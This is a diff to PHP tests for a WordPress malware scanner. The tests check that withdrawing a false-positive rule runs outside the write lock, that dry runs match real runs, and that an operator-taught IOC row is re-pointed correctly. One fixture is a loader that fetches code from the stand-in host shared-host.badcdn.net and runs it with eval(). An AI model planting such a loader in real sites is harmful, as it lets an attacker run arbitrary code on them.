@@ -28,6 +28,17 @@
  *   - it runs once per list (Database::runOnce, marker from a hash of the
  *     list). Round 2 re-ran on every upgrade and churned other rules' rows
  *     (R2-5, R2-7).
+ *
+ * Round 3 (Shakaal R3-3..R3-5):
+ *   - the files were read and the rule re-run INSIDE the write transaction:
+ *     2,000 findings held the lock 11 s, past the 10 s busy timeout, and a
+ *     concurrent scanner insert failed with "database is locked";
+ *   - the dry run checked findings against the learned rows the run was about
+ *     to forget: "would close 0 ... 7 still flagged", then the run closed 7;
+ *     after the run it still reported work a real run would not do;
+ *   - an operator teaching an unrelated loader that shared an IOC host with
+ *     wordfenceClass.php took that row over but left it on Wordfence's source,
+ *     so the whole Wordfence source was kept and 24 Wordfence files flagged.
  */
 
 require_once __DIR__ . '/assert.php';
@@ -154,6 +165,14 @@ t_eq(4, $dry['learned']['forgotten_rows'], '--dry-run reports what a real run wo
 $r = RuleWithdrawal::run(RULE);
 $l = $r['learned']; $f = $r['findings'];
 t_ok(!$r['already_done'], 'the first run does the work');
+t_eq($dry['findings'], $f,
+     'THE DRY RUN REPORTED WHAT THE RUN DID: it used to check against rows the run forgets, and said '
+   . '"would close 0" where the run closed 7');
+t_eq($dry['learned'], $l, 'and the same learned counts');
+$dryAfter = RuleWithdrawal::run(RULE, true);
+t_ok($dryAfter['already_done'], 'a dry run after the real run says this list is done, as a real run would');
+t_eq(0, $dryAfter['learned']['forgotten_rows'] + $dryAfter['findings']['closed'],
+     'and promises no work a real run would not do');
 t_eq(1, $l['forgotten_sources'], 'one source forgotten: the WooCommerce file, the only known file no operator taught');
 t_eq(4, $l['forgotten_rows'], 'its four rows: this rule\'s, and another rule\'s fingerprints of the same known file');
 t_eq(6, $l['operator_kept'],
@@ -208,10 +227,42 @@ $list = json_decode((string) file_get_contents(SG_WITHDRAWN_FP_FILE), true);
 $list[RULE]['files'][] = ['plugin' => 'example', 'version' => '1', 'path' => 'x.php', 'sha256' => str_repeat('ab', 32)];
 file_put_contents(SG_WITHDRAWN_FP_FILE, json_encode($list));
 t_ok(RuleWithdrawal::marker(RULE) !== $r['marker'], 'a changed list has a new marker');
+
+// An operator teaches an unrelated loader that fetches from a host the
+// scanner had also learned from the listed WooCommerce file.
+write_learned(array_merge(read_learned(), [['kind' => 'ioc', 'value' => 'shared-host.badcdn.net', 'from' => 'SG.WP.' . RULE,
+    'example' => $wooPath, 'why' => '', 'source_sha256' => hash('sha256', $woo), 'learned_at' => gmdate('c')]]));
+$realLoader = "<?php
+\$c = file_get_contents('https://shared-host.badcdn.net/p.txt');
+eval(\$c);
+"
+            . str_repeat("// padding so the file is learnable\n", 8);
+$rlPath = put_file('wp-content/mu-plugins/real-loader.php', $realLoader);
+LearnedSignatures::learn($rlPath, 'operator:real-loader.php', 'taught by an operator');
+$ioc = array_values(array_filter(read_learned(), fn($x) => ($x['kind'] ?? '') === 'ioc' && ($x['value'] ?? '') === 'shared-host.badcdn.net'));
+t_eq([hash('sha256', $realLoader), $rlPath], [$ioc[0]['source_sha256'] ?? null, $ioc[0]['example'] ?? null],
+     'AN OPERATOR TAKING OVER A ROW RE-POINTS IT AT THE FILE THEY TAUGHT: left on the false positive\'s source, it '
+   . 'kept that whole source and 24 Wordfence files were flagged');
 $r3 = RuleWithdrawal::run(RULE);
 t_ok(!$r3['already_done'], 'so the release that changes the list runs it once more');
 t_eq(2, $r3['learned']['forgotten_rows'], 'and forgets what was re-learned from known files since');
+t_eq(0, count($bySrc($woo)),
+     'THE OPERATOR\'S TEACH ELSEWHERE DOES NOT PIN THE WOOCOMMERCE FALSE POSITIVE: its rows are forgotten');
+t_eq(1, count(array_filter(LearnedSignatures::all(), fn($x) => ($x['value'] ?? '') === 'shared-host.badcdn.net')),
+     'and the operator\'s IOC row is kept, now on the loader they taught');
 t_ok(RuleWithdrawal::run(RULE)['already_done'], 'and not again after that');
+
+// ── The write lock ──────────────────────────────────────────────────────────
+// Reading files and re-running the rule happens in plan(), before runOnce();
+// the transaction holds only the UPDATEs, the forgetting and the marker.
+$runBody = t_fn_body(file_get_contents($ctx['repo'] . '/backend/lib/RuleWithdrawal.php'), 'run', 'php');
+$inTxn = substr($runBody, (int) strpos($runBody, 'Database::runOnce('));
+t_ok(strpos($runBody, 'self::plan(') !== false && strpos($runBody, 'self::plan(') < strpos($runBody, 'Database::runOnce('),
+     'the plan (file reads, rule checks) is made before the transaction opens');
+foreach (['file_get_contents', 'evaluate(', 'ruleFlags', 'match(', 'self::plan('] as $slow) {
+    t_ok(strpos($inTxn, $slow) === false,
+         "no $slow inside the write transaction: 2,000 of them held the lock past the 10 s busy timeout");
+}
 
 // ── Wiring ──────────────────────────────────────────────────────────────────
 $sh = file_get_contents($ctx['repo'] . '/install.sh');
